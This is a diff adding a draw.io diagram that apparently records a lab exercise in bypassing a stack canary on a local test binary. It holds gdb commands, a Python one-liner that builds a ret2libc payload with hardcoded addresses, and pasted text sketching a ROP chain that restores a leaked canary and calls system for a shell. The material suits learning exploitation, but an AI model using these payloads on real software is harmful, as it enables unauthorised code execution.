@@ -1,0 +1,149 @@
+<mxfile host="Electron" agent="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) draw.io/28.0.4 Chrome/138.0.7204.97 Electron/37.2.1 Safari/537.36" version="28.0.4">
+  <diagram name="Page-1" id="vZvD_CoFwSlMJMPnp0OT">
+    <mxGraphModel dx="1314" dy="2086" grid="1" gridSize="10" guides="1" tooltips="1" connect="1" arrows="1" fold="1" page="1" pageScale="1" pageWidth="850" pageHeight="1100" math="0" shadow="0">
+      <root>
+        <mxCell id="0" />
+        <mxCell id="1" parent="0" />
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-1" value=" gcc -fstack-protector -no-pie cookie.c -o cookie &#xa;" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="-40" width="255" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-6" value="gdb-peda -q cookie" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="267.5" y="40" width="160" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-7" value="disass main" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="262.5" y="110" width="175" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-8" value="disass vulnerable_function &#xa;" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="247.5" y="180" width="210" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-9" value="run AAAAAAAAAAAAAAAAAAAAAAAAA" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="225" y="310" width="237.5" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-10" value="b * strcpy" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="305" y="240" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="9NlxYJU0mgddxoXeZTww-2" value="" style="edgeStyle=orthogonalEdgeStyle;rounded=0;orthogonalLoop=1;jettySize=auto;html=1;" edge="1" parent="1" source="uoGZqrHCSzWVji0LkRXl-11" target="9NlxYJU0mgddxoXeZTww-1">
+          <mxGeometry relative="1" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-11" value="FIND COOKIE!!!" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="15" y="400" width="227.5" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-13" value="p $ebp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="280" y="1130" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-14" value="p system" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="280" y="1200" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-15" value="But with a format‐string vulnerability or heap exploit that grants arbitrary write, you can precisely restore the canary memory region" style="text;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="15" y="3330" width="560" height="50" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-16" value="mov eax, [ebp-12]; ret; &#xa;" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="170" y="3490" width="160" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-18" value="# leak → store at writable address → format‑string or similar &#xa;pop eax           # A1: load leaked canary &#xa;mov [ebp-0xc], eax# A2: restore canary slot &#xa;pop ebp           # A3: align stack or frame &#xa;pop ebx           # prepare for next gadgets &#xa;... &#xa;call system       # get shell or whatever &#xa;" style="whiteSpace=wrap;html=1;aspect=fixed;" parent="1" vertex="1">
+          <mxGeometry x="80" y="3390" width="297.5" height="297.5" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-19" value="Leak the canary&#xa;&#xa;Load into register (e.g., EAX)&#xa;&#xa;Write it back to EBP‑0xC with ROP&#xa;&#xa;Continue exploitation with other gadgets&#xa;&#xa;Return normally, passing the stack check&#xa;&#xa;Mastering this pattern lets you safely bypass stack canaries with ROP. Want help finding these gadgets in a specific binary or a template ROP script? Just share the binary or pdb, and we can walk through it 😎" style="whiteSpace=wrap;html=1;aspect=fixed;" parent="1" vertex="1">
+          <mxGeometry x="135" y="3660" width="320" height="320" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-20" value="Explain how cookie works" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="256.88" y="610" width="173.75" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-21" value="C" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="287.5" y="690" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-22" value="STack smashing!!!" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="287.5" y="770" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-29" value="run AAAAAAAAAAAAAAAAAAAA" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="253.13" y="840" width="177.5" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-30" value="x/30wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="281.2" y="910" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-31" value="ni" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="280" y="980" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-32" value="x/30wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="280" y="1050" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-33" value="p exit" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="280" y="1270" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-34" value="find &quot;/bin/sh&quot;" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="280" y="1340" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="uoGZqrHCSzWVji0LkRXl-35" value="c" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="280" y="1420" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-1" value="exit" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="281.88" y="1500" width="120" height="60" as="geometry" />
+        </mxCell>
+        <UserObject label="python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 24+ b&#39;\x20\x39\xdd\xb7&#39; + b&#39;\x60\x2d\xdc\xb7&#39; + b&#39;\xaa\xcf\xf3\xb7&#39;)&quot; &amp;gt; payload2.bin" link="python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 268 + b&#39;\x20\x39\xdd\xb7&#39; + b&#39;\x60\x2d\xdc\xb7&#39; + b&#39;\xaa\xcf\xf3\xb7&#39;)&quot; &gt; payload.bin" id="5hunA0D9_NH5TPzXjVh6-2">
+          <mxCell style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+            <mxGeometry x="-50" y="1580" width="760" height="60" as="geometry" />
+          </mxCell>
+        </UserObject>
+        <UserObject label="gdb --args ./cookie &quot;$(cat payload2.bin)&quot;" link="gdb --args ./dep&quot;$(cat payload.bin)&quot;" id="5hunA0D9_NH5TPzXjVh6-3">
+          <mxCell style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+            <mxGeometry x="262.5" y="1670" width="261.25" height="60" as="geometry" />
+          </mxCell>
+        </UserObject>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-4" value="disass main" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="313.75" y="1740" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-5" value="disass vulnerable_function" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="310.63" y="1810" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-6" value="b * strcpy" style="whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="307.5" y="1880" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-7" value="run" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="305" y="1950" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-8" value="x/30wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="300.63" y="2020" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-10" value="ni&lt;div&gt;&lt;br&gt;&lt;/div&gt;" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="300.63" y="2100" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-11" value="x/30wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="300.63" y="2170" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-12" value="set{int}0xbfffef9c=0x15701500" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="279.06" y="2240" width="189.37" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-13" value="copy cookie!@!!" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="448.13" y="2030" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-14" value="replace cookie" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="500" y="2240" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-15" value="c" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="300.63" y="2400" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="5hunA0D9_NH5TPzXjVh6-16" value="shell" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="300.63" y="2480" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="9NlxYJU0mgddxoXeZTww-1" value="x/50wx $esp" style="whiteSpace=wrap;html=1;rounded=0;" vertex="1" parent="1">
+          <mxGeometry x="305" y="380" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="9NlxYJU0mgddxoXeZTww-3" value="ni" style="rounded=0;whiteSpace=wrap;html=1;" vertex="1" parent="1">
+          <mxGeometry x="287.5" y="460" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="9NlxYJU0mgddxoXeZTww-4" value="" style="shape=stencil(fZbdcgIhDIWfZm8zQAg/17Z9j85U606tdqz9e/tmZ0c0uJ47xP0I5JwEBl59bp8/1kNwn6fj4W39M76ctgM/DCGM++36OJ50NPDjwKvN4bh+PR6+9i/z74/n6ctp9H74nlb4nbmSKZeJCu5vngmZ6jzzNAO7cX8FVKEsBuBKrgKg9oAE8gkCbLeUhEoEQKSUDZDLeWYRKIl8MEDRmHwfyBrBG6Amyu4+kDxxMoB3jhwgYu7TVAsVkFcWCs4CTBEoF4RctKeOxHIf8IXYpikHikAIf+MNUW94AGSSaoAoFIE3AlOyeWU+p2E5S9yfQZcQILVuQOwZdJNoS9Ls3wA5u2XZTIHECqeJ9kDpSaauRiNVcAY1QhdBzeLBli5WazpkSsBLV25uRaqWRyFawTQzRRIQYirJzq5atkBqLfouwqUxLBepthWb10vrWZY6UOAeyKCCtDV625mm9gmUC4Wc3VLJMMIE1BsA2FW9JraVlQB7n3c9oMKhCLEvIM1zBPZ25/umNQ1tVEC2G+fFCC8g398O2hNQuQlVu752DBfA+q0ptnqO5JFmeuIuo9DY7KjY71UxdJV4EntifPWorW++R/dC4t7V3DlIB5cHx2bc7eb3yvX//QNFp+bHDT/+Aw==);lineShape=1;strokeColor=default;" vertex="1" parent="1">
+          <mxGeometry x="338.86796084247567" y="420.87531245851915" width="4.672539772115556" height="4.665236216357243" as="geometry" />
+        </mxCell>
+        <mxCell id="9NlxYJU0mgddxoXeZTww-5" value="" style="shape=stencil(fZbdcgIhDIWfZm8zQAg/17Z9j85U606tdqz9e/tmZ0c0uJ47xP0I5JwEBl59bp8/1kNwn6fj4W39M76ctgM/DCGM++36OJ50NPDjwKvN4bh+PR6+9i/z74/n6ctp9H74nlb4nbmSKZeJCu5vngmZ6jzzNAO7cX8FVKEsBuBKrgKg9oAE8gkCbLeUhEoEQKSUDZDLeWYRKIl8MEDRmHwfyBrBG6Amyu4+kDxxMoB3jhwgYu7TVAsVkFcWCs4CTBEoF4RctKeOxHIf8IXYpikHikAIf+MNUW94AGSSaoAoFIE3AlOyeWU+p2E5S9yfQZcQILVuQOwZdJNoS9Ls3wA5u2XZTIHECqeJ9kDpSaauRiNVcAY1QhdBzeLBli5WazpkSsBLV25uRaqWRyFawTQzRRIQYirJzq5atkBqLfouwqUxLBepthWb10vrWZY6UOAeyKCCtDV625mm9gmUC4Wc3VLJMMIE1BsA2FW9JraVlQB7n3c9oMKhCLEvIM1zBPZ25/umNQ1tVEC2G+fFCC8g398O2hNQuQlVu752DBfA+q0ptnqO5JFmeuIuo9DY7KjY71UxdJV4EntifPWorW++R/dC4t7V3DlIB5cHx2bc7eb3yvX//QNFp+bHDT/+Aw==);lineShape=1;strokeColor=default;" vertex="1" parent="1">
+          <mxGeometry x="338.86796084247567" y="420.87531245851915" width="4.672539772115556" height="4.665236216357243" as="geometry" />
+        </mxCell>
+        <mxCell id="9NlxYJU0mgddxoXeZTww-6" value="x/50wx $esp" style="whiteSpace=wrap;html=1;rounded=0;" vertex="1" parent="1">
+          <mxGeometry x="300.63" y="540" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="9NlxYJU0mgddxoXeZTww-8" value="x/30wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" vertex="1" parent="1">
+          <mxGeometry x="305" y="2310" width="120" height="60" as="geometry" />
+        </mxCell>
+      </root>
+    </mxGraphModel>
+  </diagram>
+</mxfile>
